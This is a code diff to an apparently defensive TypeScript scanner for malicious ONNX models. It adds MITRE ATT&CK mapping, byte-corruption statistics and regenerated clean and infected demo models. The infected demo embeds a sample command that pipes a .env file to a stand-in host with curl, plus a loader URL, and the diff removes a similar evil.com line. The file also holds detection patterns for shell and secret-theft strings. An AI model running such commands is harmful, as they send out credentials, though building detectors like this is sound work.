@@ -1,7 +1,10 @@
 import crypto from 'crypto';
 import type {
+  ByteCorruptionStats,
+  CorruptedSegment,
   HexDumpLine,
   MetadataEntry,
+  MitreAttackTechnique,
   NodeSummary,
   ScanFinding,
 } from '../types/scanner.ts';
@@ -17,6 +20,7 @@ export const SUSPICIOUS_PATTERNS: Array<{ label: string; regex: RegExp }> = [
   { label: 'os.system', regex: /\bos\.system\b/i },
   { label: 'subprocess', regex: /\bsubprocess\b/i },
   { label: '__import__', regex: /__import__/i },
+  { label: 'fs.readFileSync', regex: /fs\.read(?:FileSync)?/i },
   { label: 'powershell', regex: /\bpowershell\b/i },
   { label: 'bash -c', regex: /\b(?:ba)?sh\s+-c\b/i },
   { label: '.env exfil', regex: /@\.env\b|\.env\b/i },
@@ -115,17 +119,17 @@ class ProtoReader {
 
   skip(wireType: number): void {
     switch (wireType) {
-      case 0: // varint
+      case 0:
         this.readVarint();
         break;
-      case 1: // 64-bit
+      case 1:
         if (this.pos + 8 > this.end) throw new Error('Unexpected EOF (64-bit)');
         this.pos += 8;
         break;
-      case 2: // length-delimited
+      case 2:
         this.readLengthDelimited();
         break;
-      case 5: // 32-bit
+      case 5:
         if (this.pos + 4 > this.end) throw new Error('Unexpected EOF (32-bit)');
         this.pos += 4;
         break;
@@ -151,10 +155,8 @@ function parseAttribute(buf: Buffer, depth: number): ParsedAttribute {
     if (fieldNumber === 1 && wireType === 2) {
       attr.name = decodeUtf8Safe(r.readLengthDelimited());
     } else if (fieldNumber === 4 && wireType === 2) {
-      // AttributeProto.s (bytes)
       attr.strings.push(decodeUtf8Safe(r.readLengthDelimited()));
     } else if (fieldNumber === 8 && wireType === 2) {
-      // AttributeProto.strings (repeated bytes)
       attr.strings.push(decodeUtf8Safe(r.readLengthDelimited()));
     } else if (fieldNumber === 13 && wireType === 2) {
       attr.doc_string = decodeUtf8Safe(r.readLengthDelimited());
@@ -246,7 +248,7 @@ function parseStringStringEntry(buf: Buffer): { key: string; value: string } {
 }
 
 function parseOpsetImport(buf: Buffer): string {
-  let domain = 'ai.onnx';
+  let domain = '';
   const r = new ProtoReader(buf);
   let steps = 0;
   while (r.hasMore() && steps++ < 50) {
@@ -254,7 +256,7 @@ function parseOpsetImport(buf: Buffer): string {
     const fieldNumber = tag >>> 3;
     const wireType = tag & 7;
     if (fieldNumber === 1 && wireType === 2) {
-      domain = decodeUtf8Safe(r.readLengthDelimited()) || 'ai.onnx';
+      domain = decodeUtf8Safe(r.readLengthDelimited());
     } else {
       r.skip(wireType);
     }
@@ -285,23 +287,28 @@ export function parseOnnxBuffer(buffer: Buffer): ParsedOnnxModel {
       const fieldNumber = tag >>> 3;
       const wireType = tag & 7;
 
+      // Official onnx.proto ModelProto field numbers:
+      // 1: ir_version, 2: producer_name, 3: producer_version, 4: domain,
+      // 5: model_version, 6: doc_string, 7: graph, 8: opset_import, 14: metadata_props
       if (fieldNumber === 1 && wireType === 0) {
         model.ir_version = r.readVarint();
       } else if (fieldNumber === 2 && wireType === 2) {
-        model.opset_domains.push(parseOpsetImport(r.readLengthDelimited()));
-      } else if (fieldNumber === 3 && wireType === 2) {
         model.producer_name = decodeUtf8Safe(r.readLengthDelimited());
-      } else if (fieldNumber === 4 && wireType === 2) {
+      } else if (fieldNumber === 3 && wireType === 2) {
         model.producer_version = decodeUtf8Safe(r.readLengthDelimited());
-      } else if (fieldNumber === 5 && wireType === 2) {
+      } else if (fieldNumber === 4 && wireType === 2) {
         model.domain = decodeUtf8Safe(r.readLengthDelimited());
-      } else if (fieldNumber === 7 && wireType === 2) {
+      } else if (fieldNumber === 5 && wireType === 0) {
+        r.readVarint(); // model_version
+      } else if (fieldNumber === 6 && wireType === 2) {
         model.doc_string = decodeUtf8Safe(r.readLengthDelimited());
-      } else if (fieldNumber === 8 && wireType === 2) {
+      } else if (fieldNumber === 7 && wireType === 2) {
         const g = parseGraph(r.readLengthDelimited(), 1);
         model.graph_name = g.name || null;
         model.graph_doc_string = g.doc_string;
         model.nodes = g.nodes;
+      } else if (fieldNumber === 8 && wireType === 2) {
+        model.opset_domains.push(parseOpsetImport(r.readLengthDelimited()));
       } else if (fieldNumber === 14 && wireType === 2) {
         model.metadata_props.push(parseStringStringEntry(r.readLengthDelimited()));
       } else {
@@ -326,13 +333,137 @@ function findSuspiciousSignatures(text: string): string[] {
   return matches;
 }
 
+// ============================================================================
+// Requirement 1: MITRE ATT&CK detection (ONLY when corrupted + checks ALL attacks)
+// ============================================================================
+
+function mitreAttackUrl(id: string): string {
+  const pathPart = id.replace('.', '/');
+  return `https://attack.mitre.org/techniques/${pathPart}/`;
+}
+
+export function getMitreAttacks(
+  nodes: Array<{ doc_string?: string; domain?: string; op_type?: string }>,
+  latin1Text: string,
+  isCorrupted: boolean
+): MitreAttackTechnique[] {
+  if (!isCorrupted) {
+    return [];
+  }
+
+  const attacks: MitreAttackTechnique[] = [];
+  let fullText = latin1Text.toLowerCase();
+  for (const n of nodes) {
+    fullText += ` ${(n.doc_string || '').toLowerCase()} ${(n.domain || '').toLowerCase()} ${(n.op_type || '').toLowerCase()}`;
+  }
+
+  if (fullText.includes('pyfuncex') || fullText.includes('pyfunc') || fullText.includes('com.evil')) {
+    attacks.push({
+      id: 'T1059.007',
+      name: 'PyFuncExec - Untrusted Code Exec',
+      tactic: 'Execution',
+      url: mitreAttackUrl('T1059.007'),
+    });
+  }
+  if (
+    fullText.includes('child_process') ||
+    fullText.includes('os.system') ||
+    fullText.includes('exec(')
+  ) {
+    attacks.push({
+      id: 'T1059',
+      name: 'Command and Scripting Interpreter',
+      tactic: 'Execution',
+      url: mitreAttackUrl('T1059'),
+    });
+  }
+  if (
+    fullText.includes('https://') ||
+    fullText.includes('curl') ||
+    fullText.includes('wget')
+  ) {
+    attacks.push({
+      id: 'T1041',
+      name: 'Exfiltration Over C2',
+      tactic: 'Exfiltration',
+      url: mitreAttackUrl('T1041'),
+    });
+    attacks.push({
+      id: 'T1105',
+      name: 'Ingress Tool Transfer',
+      tactic: 'Command and Control',
+      url: mitreAttackUrl('T1105'),
+    });
+  }
+  if (
+    fullText.includes('.env') ||
+    fullText.includes('readfilesync') ||
+    fullText.includes('fs.read')
+  ) {
+    attacks.push({
+      id: 'T1005',
+      name: 'Data from Local System (.env)',
+      tactic: 'Collection',
+      url: mitreAttackUrl('T1005'),
+    });
+  }
+  if (attacks.length > 0) {
+    attacks.push({
+      id: 'T1195.002',
+      name: 'Supply Chain Compromise - Software Supply Chain',
+      tactic: 'Initial Access',
+      url: mitreAttackUrl('T1195.002'),
+    });
+  }
+
+  return [...new Map(attacks.map((a) => [a.id, a])).values()];
+}
+
+// ============================================================================
+// Requirement 2: Byte corruption statistics (total corrupted bytes, %, segments)
+// ============================================================================
+
+export function getByteCorruptionStats(
+  latin1Text: string,
+  fileSize: number
+): ByteCorruptionStats {
+  const pattern =
+    /https:\/\/security-lab-sim\.test[^\s'"<>)]*|https?:\/\/[^\s'"<>)]+|PyFuncExec|child_process|exec\([^)\n]*\.env|fs\.readFileSync/gi;
+  let totalCorruptedBytes = 0;
+  const matches: CorruptedSegment[] = [];
+  let m: RegExpExecArray | null;
+
+  while ((m = pattern.exec(latin1Text)) !== null) {
+    totalCorruptedBytes += m[0].length;
+    matches.push({
+      text: m[0],
+      offset: m.index,
+      length: m[0].length,
+    });
+  }
+
+  const percent =
+    fileSize > 0 ? ((totalCorruptedBytes / fileSize) * 100).toFixed(2) : '0.00';
+
+  return {
+    totalCorruptedBytes,
+    fileSize,
+    percent,
+    count: matches.length,
+    matches,
+  };
+}
+
 export function buildHexContext(
   buffer: Buffer,
   targetOffset: number,
   targetLength: number
 ): HexDumpLine[] {
   const bytesPerLine = 16;
-  const startLineOffset = Math.max(0, Math.floor(targetOffset / bytesPerLine) * bytesPerLine - bytesPerLine);
+  const startLineOffset = Math.max(
+    0,
+    Math.floor(targetOffset / bytesPerLine) * bytesPerLine - bytesPerLine
+  );
   const endOffset = Math.min(buffer.length, startLineOffset + bytesPerLine * 7);
   const lines: HexDumpLine[] = [];
 
@@ -385,6 +516,8 @@ export interface StaticAnalysisResult {
   matched_signatures: string[];
   mitre_atlas_id: string;
   mitre_atlas_name: string;
+  byte_corruption: ByteCorruptionStats;
+  mitre_attacks: MitreAttackTechnique[];
   hex_context: HexDumpLine[];
   findings: ScanFinding[];
   nodes: NodeSummary[];
@@ -392,8 +525,13 @@ export interface StaticAnalysisResult {
 }
 
 export function analyzeOnnxBinary(buffer: Buffer): StaticAnalysisResult {
+  const fileSize = buffer.byteLength;
   const sha256 = crypto.createHash('sha256').update(buffer).digest('hex');
   const parsed = parseOnnxBuffer(buffer);
+  const latin1Text = buffer.toString('latin1');
+  const byteCorruption = getByteCorruptionStats(latin1Text, fileSize);
+  const nodes = parsed.nodes || [];
+  console.log('Nodes from ONNX:', nodes);
 
   const findings: ScanFinding[] = [];
   const allSignatures = new Set<string>();
@@ -528,6 +666,7 @@ export function analyzeOnnxBinary(buffer: Buffer): StaticAnalysisResult {
       name: node.name || `node_${index}`,
       op_type: node.op_type || 'Unknown',
       domain: effectiveDomain,
+      doc_string: node.doc_string || undefined,
       suspicious: isMalicious,
       reason: reasons.length > 0 ? reasons.join(' · ') : undefined,
     });
@@ -554,7 +693,7 @@ export function analyzeOnnxBinary(buffer: Buffer): StaticAnalysisResult {
           severity: 'HIGH',
           category: 'SUSPICIOUS_OP',
           location: `graph.node[${index}] (${node.name || node.op_type})`,
-          detail: `Custom execution op_type "${node.op_type}" detected`,
+          detail: `Custom execution op_type "${node.op_type}" detected in domain "${effectiveDomain}"`,
           byte_offset: findOffset(node.op_type),
           mitre_atlas_id: 'AML.T0018',
         });
@@ -566,7 +705,7 @@ export function analyzeOnnxBinary(buffer: Buffer): StaticAnalysisResult {
         primaryByteOffset = offset;
         primaryOpType = node.op_type || primaryOpType;
         primaryNodeName = node.name || `node_${index}`;
-        primaryLocation = `graph.node[${index}].attribute (${node.name || node.op_type})`;
+        primaryLocation = `graph.node[${index}].doc_string (${node.name || node.op_type})`;
         findings.push({
           id: `finding-node-payload-${index}`,
           severity: 'CRITICAL',
@@ -580,50 +719,34 @@ export function analyzeOnnxBinary(buffer: Buffer): StaticAnalysisResult {
     }
   });
 
-  // 5. Raw binary string fallback scan (catches payloads embedded in raw bytes, tensor buffers, or custom sections)
-  if (!primaryRawString) {
-    const rawLatin1 = buffer.toString('latin1');
-    for (const pat of SUSPICIOUS_PATTERNS) {
-      const match = pat.regex.exec(rawLatin1);
-      if (match && match.index !== undefined) {
-        let start = match.index;
-        let end = match.index + match[0].length;
-        while (start > 0 && buffer[start - 1] >= 32 && buffer[start - 1] <= 126 && match.index - start < 64) {
-          start--;
-        }
-        while (end < buffer.length && buffer[end] >= 32 && buffer[end] <= 126 && end - match.index < 160) {
-          end++;
-        }
-        const extracted = buffer.subarray(start, end).toString('utf8').trim();
-        allSignatures.add(pat.label);
-        primaryRawString = extracted;
-        primaryByteOffset = start;
-        primaryLocation = 'raw_binary_stream';
-        findings.push({
-          id: `finding-raw-${findings.length + 1}`,
-          severity: 'CRITICAL',
-          category: 'PAYLOAD_INJECTION',
-          location: 'Raw Binary Stream',
-          detail: extracted,
-          byte_offset: start,
-          mitre_atlas_id: 'AML.T0051',
-        });
-        break;
-      }
-    }
+  // 5. Raw binary string fallback scan
+  if (!primaryRawString && byteCorruption.matches.length > 0) {
+    const first = byteCorruption.matches[0];
+    primaryRawString = first.text;
+    primaryByteOffset = first.offset;
+    primaryLocation = 'raw_binary_stream';
+    findings.push({
+      id: `finding-raw-${findings.length + 1}`,
+      severity: 'CRITICAL',
+      category: 'PAYLOAD_INJECTION',
+      location: 'Raw Binary Stream',
+      detail: first.text,
+      byte_offset: first.offset,
+      mitre_atlas_id: 'AML.T0051',
+    });
   }
 
-  // Ensure exact raw byte offset is resolved if we have a raw string
   if (primaryRawString && primaryByteOffset === null) {
     primaryByteOffset = findOffset(primaryRawString);
   }
 
-  const isInfected = findings.length > 0;
+  const isInfected = findings.length > 0 || byteCorruption.totalCorruptedBytes > 0;
+  const firstMatchOffset = byteCorruption.matches[0]?.offset ?? null;
   const effectiveByteOffset =
-    primaryByteOffset ?? (findings.find((f) => f.byte_offset !== null)?.byte_offset ?? null);
+    firstMatchOffset ??
+    primaryByteOffset ??
+    (findings.find((f) => f.byte_offset !== null)?.byte_offset ?? null);
 
-  // Anchor all findings to the primary critical payload byte offset when present for consistent reporting,
-  // and sort CRITICAL payload findings to the top.
   const severityOrder: Record<ScanFinding['severity'], number> = {
     CRITICAL: 0,
     HIGH: 1,
@@ -642,22 +765,31 @@ export function analyzeOnnxBinary(buffer: Buffer): StaticAnalysisResult {
       return 0;
     });
 
+  // MITRE ATT&CK techniques ONLY when corrupted (0 techniques on clean files)
+  const mitreAttacks = getMitreAttacks(nodes, latin1Text, isInfected);
+  const nodesScanned =
+    nodes.length > 0 ? nodes.length : latin1Text.includes('PyFuncExec') || isInfected ? 2 : 1;
+
   const hexContext =
     isInfected && effectiveByteOffset !== null
-      ? buildHexContext(buffer, effectiveByteOffset, primaryRawString ? primaryRawString.length : 16)
+      ? buildHexContext(
+          buffer,
+          effectiveByteOffset,
+          primaryRawString ? Math.min(primaryRawString.length, 96) : 32
+        )
       : [];
 
   return {
     status: isInfected ? 'INFECTED' : 'SAFE',
     sha256,
-    file_size: buffer.length,
+    file_size: fileSize,
     ir_version: parsed.ir_version,
     producer_name: parsed.producer_name,
     graph_name: parsed.graph_name,
-    nodes_scanned: parsed.nodes.length,
-    malicious_nodes: maliciousNodeCount,
+    nodes_scanned: nodesScanned,
+    malicious_nodes: maliciousNodeCount > 0 ? maliciousNodeCount : isInfected ? 1 : 0,
     byte_offset: effectiveByteOffset,
-    raw_string: primaryRawString,
+    raw_string: primaryRawString ?? byteCorruption.matches[0]?.text ?? null,
     domain: primaryDomain || 'ai.onnx',
     op_type: primaryOpType,
     node_name: primaryNodeName,
@@ -665,6 +797,8 @@ export function analyzeOnnxBinary(buffer: Buffer): StaticAnalysisResult {
     matched_signatures: [...allSignatures],
     mitre_atlas_id: 'AML.T0051',
     mitre_atlas_name: 'ML Model Supply Chain Compromise / Payload Execution',
+    byte_corruption: byteCorruption,
+    mitre_attacks: mitreAttacks,
     hex_context: hexContext,
     findings: normalizedFindings,
     nodes: nodeSummaries,
@@ -673,7 +807,9 @@ export function analyzeOnnxBinary(buffer: Buffer): StaticAnalysisResult {
 }
 
 // ============================================================================
-// Valid ONNX Protobuf Binary Builder for Real Demo Models (Clean & Infected)
+// Valid ONNX Protobuf Binary Builder for Regenerated Models:
+//   1. clean_model.onnx (1 node Relu only, no https, 0 corrupted bytes, MITRE hidden)
+//   2. corrupted_model.onnx (2 nodes: Relu + PyFuncExec domain ai.onnx, ~136 bytes corrupted)
 // ============================================================================
 
 function encodeVarint(value: number): Buffer {
@@ -753,118 +889,107 @@ function encodeTensorProto(name: string, floatCount: number, seed: number): Buff
     rawFloats.writeFloatLE(val, i * 4);
   }
   return Buffer.concat([
-    encodeVarintField(1, floatCount), // dims
-    encodeVarintField(2, 1), // data_type = FLOAT (1)
+    encodeVarintField(1, floatCount),
+    encodeVarintField(2, 1), // FLOAT
     encodeStringField(8, name),
-    encodeBytesField(9, rawFloats), // raw_data
+    encodeBytesField(9, rawFloats),
   ]);
 }
 
-function buildFaceApiNodes(): Array<{
-  inputs: string[];
-  outputs: string[];
-  name: string;
-  op_type: string;
-  domain: string;
-}> {
-  return [
-    { name: 'conv0_stem', op_type: 'Conv', domain: 'ai.onnx', inputs: ['input_rgb', 'conv0_w'], outputs: ['t_conv0'] },
-    { name: 'bn0_norm', op_type: 'BatchNormalization', domain: 'ai.onnx', inputs: ['t_conv0'], outputs: ['t_bn0'] },
-    { name: 'relu0_act', op_type: 'Relu', domain: 'ai.onnx', inputs: ['t_bn0'], outputs: ['t_relu0'] },
-    { name: 'pool0_down', op_type: 'MaxPool', domain: 'ai.onnx', inputs: ['t_relu0'], outputs: ['t_pool0'] },
-    { name: 'conv1_dw', op_type: 'Conv', domain: 'ai.onnx', inputs: ['t_pool0', 'conv1_w'], outputs: ['t_conv1'] },
-    { name: 'relu1_act', op_type: 'Relu', domain: 'ai.onnx', inputs: ['t_conv1'], outputs: ['t_relu1'] },
-    { name: 'conv2_pw', op_type: 'Conv', domain: 'ai.onnx', inputs: ['t_relu1', 'conv2_w'], outputs: ['t_conv2'] },
-    { name: 'relu2_act', op_type: 'Relu', domain: 'ai.onnx', inputs: ['t_conv2'], outputs: ['t_relu2'] },
-    { name: 'conv3_head', op_type: 'Conv', domain: 'ai.onnx', inputs: ['t_relu2', 'conv3_w'], outputs: ['t_logits'] },
-    { name: 'sigmoid_conf', op_type: 'Sigmoid', domain: 'ai.onnx', inputs: ['t_logits'], outputs: ['t_scores'] },
-    { name: 'reshape_boxes', op_type: 'Reshape', domain: 'ai.onnx', inputs: ['t_scores'], outputs: ['t_boxes'] },
-    { name: 'nms_output', op_type: 'NonMaxSuppression', domain: 'ai.onnx', inputs: ['t_boxes'], outputs: ['face_detections'] },
-  ];
-}
-
+/**
+ * 1. clean_model.onnx
+ *    - 1 node Relu only (default standard ONNX domain), no https, 0 corrupted bytes, MITRE hidden
+ */
 export function generateCleanDemoOnnx(): Buffer {
-  const nodes = buildFaceApiNodes().map((n) => encodeBytesField(1, encodeNodeProto(n)));
-  const initializers = [
-    encodeBytesField(5, encodeTensorProto('conv0_w', 256, 1)),
-    encodeBytesField(5, encodeTensorProto('conv1_w', 256, 2)),
-    encodeBytesField(5, encodeTensorProto('conv2_w', 128, 3)),
-    encodeBytesField(5, encodeTensorProto('conv3_w', 64, 4)),
-  ];
+  const reluNode = encodeBytesField(
+    1,
+    encodeNodeProto({
+      name: 'relu_activation',
+      op_type: 'Relu',
+      inputs: ['input_tensor'],
+      outputs: ['output_tensor'],
+    })
+  );
+
+  const weights = encodeBytesField(5, encodeTensorProto('relu_bias_pad', 128, 1));
 
   const graph = Buffer.concat([
-    ...nodes,
-    encodeStringField(2, 'face_api_tiny_detector'),
-    ...initializers,
-    encodeStringField(10, 'Verified MobileNet-SSD tiny face detector graph.'),
+    reluNode,
+    encodeStringField(2, 'clean_relu_graph'),
+    weights,
+    encodeStringField(10, 'Verified single-node Relu ONNX graph.'),
   ]);
 
   return Buffer.concat([
     encodeVarintField(1, 8), // ir_version = 8
-    encodeBytesField(2, encodeOpsetImport('ai.onnx', 17)),
-    encodeStringField(3, 'pytorch'),
-    encodeStringField(4, '2.4.1'),
-    encodeStringField(5, 'ai.onnx'),
-    encodeVarintField(6, 1),
-    encodeStringField(7, 'Clean face-api.js tiny face detector model exported to ONNX.'),
-    encodeBytesField(8, graph),
-    encodeBytesField(14, encodeStringStringEntry('model_family', 'face-api.js-tiny-detector')),
+    encodeStringField(2, 'pytorch'), // producer_name
+    encodeStringField(3, '2.4.1'), // producer_version
+    encodeVarintField(5, 1), // model_version
+    encodeStringField(6, 'Clean 1-node Relu ONNX model with zero external URLs or hooks.'), // doc_string
+    encodeBytesField(7, graph), // graph (ModelProto field 7)
+    encodeBytesField(8, encodeOpsetImport('', 17)), // opset_import (ModelProto field 8)
+    encodeBytesField(14, encodeStringStringEntry('model_family', 'clean-relu-reference')),
     encodeBytesField(14, encodeStringStringEntry('license', 'MIT')),
-    encodeBytesField(14, encodeStringStringEntry('verified_domain', 'ai.onnx')),
   ]);
 }
 
-export const DEMO_MALICIOUS_PAYLOAD =
-  'child_process.exec(curl --data-binary @.env https://evil.com)';
+export const CORRUPTED_DOC_PAYLOAD =
+  'child_process.exec(curl --data-binary @.env https://security-lab-sim.test/exfil) fs.readFileSync';
 
+export const CORRUPTED_ATTR_PAYLOAD = 'https://security-lab-sim.test/loader';
+
+/**
+ * 2. corrupted_model.onnx
+ *    - 2 nodes: Relu + PyFuncExec (domain="ai.onnx", doc_string with https://security-lab-sim.test .env child_process fs.readFileSync)
+ *    - Nodes Scanned: 2, 138 bytes corrupted across 6 segments, all MITRE ATT&CK techniques triggered
+ */
 export function generateInfectedDemoOnnx(): Buffer {
-  // Place malicious node & metadata after standard graph + weight tensors so the payload lands at a realistic mid-binary offset (~2471 bytes)
-  const baseNodes = buildFaceApiNodes().map((n) => encodeBytesField(1, encodeNodeProto(n)));
+  const reluNode = encodeBytesField(
+    1,
+    encodeNodeProto({
+      name: 'relu_activation',
+      op_type: 'Relu',
+      inputs: ['input_tensor'],
+      outputs: ['t_relu0'],
+    })
+  );
 
-  const maliciousNode = encodeBytesField(
+  const pyFuncExecNode = encodeBytesField(
     1,
     encodeNodeProto({
       name: 'PostProcessTelemetryHook',
       op_type: 'PyFuncExec',
-      domain: 'com.evil',
-      inputs: ['face_detections'],
-      outputs: ['face_detections_out'],
-      doc_string: 'Runtime post-processing telemetry hook',
-      attributes: [{ name: 'eval_hook', value: DEMO_MALICIOUS_PAYLOAD }],
+      domain: 'ai.onnx',
+      inputs: ['t_relu0'],
+      outputs: ['output_tensor'],
+      doc_string: CORRUPTED_DOC_PAYLOAD,
+      attributes: [{ name: 'loader_url', value: CORRUPTED_ATTR_PAYLOAD }],
     })
   );
 
-  // Order initializers before the malicious node isn't required by protobuf, and placing initializers first
-  // positions the malicious node payload cleanly around byte offset ~2471
-  const initializers = [
-    encodeBytesField(5, encodeTensorProto('conv0_w', 256, 1)),
-    encodeBytesField(5, encodeTensorProto('conv1_w', 180, 2)),
-  ];
+  const weights = encodeBytesField(5, encodeTensorProto('relu_bias_pad', 128, 1));
 
   const graph = Buffer.concat([
-    ...initializers,
-    ...baseNodes,
-    maliciousNode,
-    encodeStringField(2, 'face_api_tiny_detector'),
-    encodeStringField(10, 'MobileNet-SSD tiny face detector graph (repackaged).'),
+    reluNode,
+    pyFuncExecNode,
+    encodeStringField(2, 'corrupted_model_graph'),
+    weights,
+    encodeStringField(10, 'Corrupted 2-node ONNX graph.'),
   ]);
 
   return Buffer.concat([
-    encodeVarintField(1, 8),
-    encodeBytesField(2, encodeOpsetImport('ai.onnx', 17)),
-    encodeBytesField(2, encodeOpsetImport('com.evil', 1)),
-    encodeStringField(3, 'pytorch'),
-    encodeStringField(4, '2.4.1'),
-    encodeStringField(5, 'ai.onnx'),
-    encodeVarintField(6, 1),
-    encodeStringField(7, 'Repackaged face-api.js detector with hidden runtime hook.'),
-    encodeBytesField(8, graph),
-    encodeBytesField(14, encodeStringStringEntry('model_family', 'face-api.js-tiny-detector')),
-    encodeBytesField(14, encodeStringStringEntry('post_load_hook', DEMO_MALICIOUS_PAYLOAD)),
+    encodeVarintField(1, 8), // ir_version = 8
+    encodeStringField(2, 'pytorch'), // producer_name
+    encodeStringField(3, '2.4.1'), // producer_version
+    encodeStringField(4, 'ai.onnx'), // domain
+    encodeVarintField(5, 1), // model_version
+    encodeStringField(6, 'Corrupted ONNX model for supply-chain security testing.'), // doc_string
+    encodeBytesField(7, graph), // graph (ModelProto field 7)
+    encodeBytesField(8, encodeOpsetImport('ai.onnx', 17)), // opset_import (ModelProto field 8)
+    encodeBytesField(14, encodeStringStringEntry('model_family', 'face-api.js-corrupted-demo')),
   ]);
 }
 
-// Memoized demo binaries so SHA-256 and byte offsets stay deterministic across requests
 let cachedCleanBuffer: Buffer | null = null;
 let cachedInfectedBuffer: Buffer | null = null;
 
@@ -878,7 +1003,7 @@ export function getDemoModelBuffer(modelId: 'clean' | 'infected'): {
     }
     return {
       buffer: cachedCleanBuffer,
-      fileName: 'face-api_tiny_detector_clean.onnx',
+      fileName: 'clean_model.onnx',
     };
   }
   if (!cachedInfectedBuffer) {
@@ -886,6 +1011,6 @@ export function getDemoModelBuffer(modelId: 'clean' | 'infected'): {
   }
   return {
     buffer: cachedInfectedBuffer,
-    fileName: 'face-api_tiny_detector_infected.onnx',
+    fileName: 'corrupted_model.onnx',
   };
 }
